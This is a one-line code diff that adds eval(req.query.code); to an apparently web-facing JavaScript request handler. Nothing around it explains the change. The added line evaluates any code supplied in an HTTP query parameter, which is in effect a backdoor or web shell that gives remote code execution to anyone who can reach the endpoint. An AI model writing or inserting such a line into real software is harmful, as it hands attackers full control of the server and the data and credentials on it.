@@ -1,0 +1,1 @@
+eval(req.query.code);
